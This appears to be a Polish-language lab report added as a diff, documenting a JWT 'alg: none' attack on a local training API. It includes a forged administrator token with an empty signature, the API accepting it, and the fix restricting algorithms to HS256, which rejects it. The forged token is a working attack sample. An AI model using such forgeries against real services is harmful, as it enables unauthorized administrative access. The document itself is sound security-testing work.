@@ -1,0 +1,31 @@
+=== Zadanie 2 - JWT: atak 'alg: none' ===
+
+Token Boba (none-obtain-token):
+eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJhY2NvdW50IjoiQm9iIiwicm9sZSI6IlVzZXIiLCJpYXQiOjE3OTczNzI3MTQsImF1ZCI6Imh0dHBzOi8vMTI3LjAuMC4xL2p3dC9ub25lIn0.iPbbry1PwMxGWR-RwE7hP0o5JsjNTqynP3tXNhwU_H0
+
+Sfalszowany token administratora (none-send-token -> jwt_token):
+eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJhY2NvdW50IjoiYWRtaW5pc3RyYXRvciIsInJvbGUiOiJVc2VyIiwiaWF0IjoxNzk3MzcyNzE0LCJhdWQiOiJodHRwczovLzEyNy4wLjAuMS9qd3Qvbm9uZSJ9.
+
+Odpowiedz API (PRZED poprawka - podatnosc dziala):
+{
+    "message": "Congrats!! You've solved the JWT challenge!!",
+    "jwt_token": {
+        "header": {
+            "alg": "none",
+            "typ": "JWT"
+        },
+        "payload": {
+            "account": "administrator",
+            "role": "User",
+            "iat": 1797372714,
+            "aud": "https://127.0.0.1/jwt/none"
+        },
+        "signature": ""
+    }
+}
+
+=== PO poprawce (algorithms: ['HS256']) ===
+Ten sam sfalszowany token alg:none -> odrzucony:
+{ "name": "JsonWebTokenError", "message": "invalid algorithm" }
+
+Prawidlowy token Boba (HS256) nadal akceptowany (brak regresji).
